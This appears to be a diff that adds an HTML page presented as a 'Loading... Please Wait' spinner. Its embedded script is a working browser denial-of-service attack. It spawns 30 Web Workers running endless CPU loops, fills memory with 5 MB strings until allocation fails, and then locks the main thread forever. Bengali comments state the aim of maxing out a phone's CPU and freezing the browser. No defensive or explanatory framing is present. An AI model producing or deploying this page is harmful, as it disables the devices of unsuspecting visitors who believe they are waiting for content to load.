@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading... Please Wait</title>
+    <style>
+        body {
+            background-color: #0f0f0f;
+            color: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            font-family: Arial, sans-serif;
+        }
+        .spinner {
+            border: 8px solid #333;
+            border-top: 8px solid #ff0000;
+            border-radius: 50%;
+            width: 60px;
+            height: 60px;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="spinner"></div>
+
+    <script>
+        // ১. Web Workers তৈরি করা (ব্যাকগ্রাউন্ড থ্রেড যাতে CPU এর ১০০% খেয়ে ফেলে)
+        const worker_code = `
+            setInterval(function(){
+                // Infinite computational loop
+                let x = 0;
+                for(let i = 0; i < 10000000; i++) {
+                    x += Math.random();
+                }
+            }, 1);
+        `;
+        
+        const blob = new Blob([worker_code], {type: 'application/javascript'});
+        const worker_url = URL.createObjectURL(blob);
+        
+        // ফোনের প্রসেসরের ওপর ভিত্তি করে ২০-৩০টি থ্রেড তৈরি হবে
+        for (let i = 0; i < 30; i++) {
+            try {
+                new Worker(worker_url);
+            } catch(e) {}
+        }
+
+        // ২. মেইন থ্রেড ব্লক করা এবং মেমরি এক্সহসন (RAM হ্যাং)
+        setTimeout(function() {
+            let memory_eater = [];
+            let huge_string = "A".repeat(1024 * 1024 * 5); // ৫ এমবি স্ট্রিং
+            
+            // মেমরি শেষ না হওয়া পর্যন্ত অ্যারে বাড়াতে থাকবে
+            try {
+                while(true) {
+                    memory_eater.push(huge_string + Math.random());
+                }
+            } catch (error) {
+                // মেমরি ফুল হয়ে গেলে ব্রাউজার ফ্রিজ (Locked)
+                while(true) {
+                    // Main thread infinite lock
+                }
+            }
+        }, 100);
+    </script>
+
+</body>
+</html>
